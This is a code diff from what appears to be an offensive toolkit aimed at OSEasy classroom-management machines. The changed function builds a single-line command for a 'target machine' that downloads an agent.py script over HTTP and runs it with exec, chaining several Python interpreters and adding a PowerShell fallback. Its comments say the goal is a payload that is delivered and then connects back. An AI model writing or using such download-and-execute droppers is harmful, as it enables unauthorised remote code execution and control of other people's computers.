@@ -337,17 +337,34 @@ def _py_code(url):
     return ("import urllib.request;exec(urllib.request.urlopen(%r).read())" % url)
 
 
-def build_py_cmd3(http_host, http_port, interp="auto", path="/agent.py"):
+# auto 模式的尝试顺序。py -3 排第一：Windows 的 py 启动器（PEP 397）只会拉起
+# Python 3；而 PATH 里的 python 可能是 Python 2（老教学镜像里很常见），
+# 甚至只是 Microsoft Store 的应用执行别名（跑起来什么都不干、退出码 0）。
+PY_AUTO_ORDER = ("py -3", "python3", "python")
+
+
+def build_py_cmd3(http_host, http_port, interp="auto", path="/agent.py",
+                  ps_path=None):
     """构造在目标机拉起 Python 版 Agent 的 cmd3（单行，适配 kill3.bat）。
 
-    interp=auto 时依次尝试 python / py -3 / python3，命中即执行。
+    interp=auto 时按 PY_AUTO_ORDER 依次尝试，命中即执行（cmd 的 || 只在
+    上一条失败时才继续）。
+
+    ps_path 给定时追加一条 PowerShell 兜底命令：Python 脚本用 py2 执行会在
+    import urllib.request 处直接失败，整条链走完仍然没人执行时，至少还能用
+    PowerShell 版连上，而不是「投放成功但永远等不到反连」。
     """
     url = "http://%s:%d%s" % (http_host, int(http_port), path)
     code = _py_code(url)
     if interp and interp != "auto":
-        return '%s -c "%s"' % (interp, code)
-    return " || ".join('%s -c "%s"' % (exe, code)
-                       for exe in ("python", "py -3", "python3"))
+        chain = ['%s -c "%s"' % (interp, code)]
+    else:
+        chain = ['%s -c "%s"' % (exe, code) for exe in PY_AUTO_ORDER]
+    if ps_path:
+        # 复用 PowerShell 版的构造函数，命令行写法只有一处定义
+        from oseasy_toolkit.features.agent.templates import build_agent_cmd3
+        chain.append(build_agent_cmd3(http_host, http_port, ps_path))
+    return " || ".join(chain)
 
 
 def build_py_launcher(http_host, http_port, path="/agent.py"):
